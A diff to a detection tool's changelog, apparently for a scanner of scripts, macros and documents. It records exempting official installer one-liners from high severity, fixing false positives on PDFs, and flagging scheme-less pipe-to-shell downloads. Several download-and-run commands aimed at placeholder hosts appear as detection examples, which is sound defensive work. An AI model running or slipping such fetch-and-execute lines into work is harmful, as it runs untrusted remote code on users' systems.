@@ -6,6 +6,26 @@ and the project aims to follow [Semantic Versioning](https://semver.org/).
 
 ## [Unreleased]
 
+### Fixed (2026-12-23, detection: ordinary scripts and pictures, CR-61 and CR-62)
+
+- A script that gets a well-known program from its maker (`irm https://get.scoop.sh | iex`, the
+  installers of uv, bun, Rust, Docker, Chocolatey and others) was `High` or `Critical`, like one
+  that runs an unknown download. Such a command is left out now when its address is exactly the
+  official one, over https, with no switch that changes where the script comes from
+  (`detectors/known_installers.py`). Everything else in the script counts as before.
+- `redis.eval(...)`, `connection.Execute(...)` and the words "to execute the command" in a text are
+  no sign of hidden code any more.
+- PDF files written by Mac OS X 10.6 and packages of Adobe AIR were called encrypted (`High`) for
+  a wrong or missing checksum behind data that are whole. Letters inside a packed picture were
+  taken for actions of a PDF (`Medium`).
+
+### Added (2026-12-23, CR-61)
+
+- `irm example.test/a | iex`, `curl example.test/a | cmd` and `curl 203.0.113.9/a | bash` download and
+  run a script like the same lines with `http://`, which PowerShell, curl and wget add themselves. They
+  were `Low` or `Clean` and are `High` now. So is a program for Node.js that pipes a download from
+  plain http or from a bare number into a shell.
+
 ### Added (2026-12-23, detection: macros that delete, copy or send without asking, CR-59)
 
 - A macro that starts by itself and deletes a document of the user or its own workbook, copies
